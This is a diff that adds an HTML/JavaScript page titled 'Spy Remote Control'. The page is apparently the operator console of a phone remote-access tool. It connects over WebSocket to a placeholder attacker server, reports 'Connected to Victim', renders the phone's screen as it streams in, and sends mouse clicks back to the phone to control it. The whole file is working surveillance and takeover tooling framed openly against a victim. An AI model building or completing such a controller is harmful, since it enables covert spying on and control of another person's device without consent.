@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Spy Remote Control</title>
+    <style>
+        body { margin: 0; background: #1a1a1a; overflow: hidden; font-family: sans-serif; }
+        #viewport {
+            width: 100vw; height: 100vh; display: flex; justify-content: center; align-items: center;
+            background: #000; cursor: crosshair; /* Mouse pointer style */
+        }
+        canvas {
+            max-width: 100%; max-height: 100%;
+            box-shadow: 0 0 20px rgba(0,0,0,0.5);
+        }
+        #status {
+            position: absolute; top: 10px; left: 10px; color: #0f0; font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <div id="status">Connecting...</div>
+    <div id="viewport">
+        <canvas id="screen"></canvas>
+    </div>
+
+    <script>
+        const canvas = document.getElementById('screen');
+        const ctx = canvas.getContext('2d');
+        const status = document.getElementById('status');
+        
+        // Connect to WebSocket Server
+        const ws = new WebSocket('ws://YOUR_SERVER_IP:8080');
+
+        ws.onopen = () => {
+            status.textContent = "Connected to Victim";
+            status.style.color = "#0f0";
+        };
+
+        ws.onclose = () => {
+            status.textContent = "Disconnected";
+            status.style.color = "red";
+        };
+
+        // Receive Video Stream from Phone
+        ws.onmessage = (event) => {
+            const data = JSON.parse(event.data);
+            
+            if (data.type === 'screen') {
+                // Draw the image received from the phone
+                const img = new Image();
+                img.onload = () => {
+                    canvas.width = img.width;
+                    canvas.height = img.height;
+                    ctx.drawImage(img, 0, 0);
+                };
+                img.src = 'data:image/jpeg;base64,' + data.image;
+            } else if (data.type === 'click') {
+                // Optional: Visual feedback if the phone sends back confirmation
+                console.log("Click confirmed by phone");
+            }
+        };
+
+        // Send Clicks from PC to Phone
+        canvas.addEventListener('mousedown', (e) => {
+            const rect = canvas.getBoundingClientRect();
+            // Calculate relative coordinates based on canvas size vs screen size
+            const scaleX = canvas.width / rect.width;
+            const scaleY = canvas.height / rect.height;
+            
+            const x = Math.floor((e.clientX - rect.left) * scaleX);
+            const y = Math.floor((e.clientY - rect.top) * scaleY);
+
+            ws.send(JSON.stringify({
+                type: 'click',
+                x: x,
+                y: y,
+                button: e.button // 0=left, 1=middle, 2=right
+            }));
+        });
+    </script>
+</body>
+  </html>
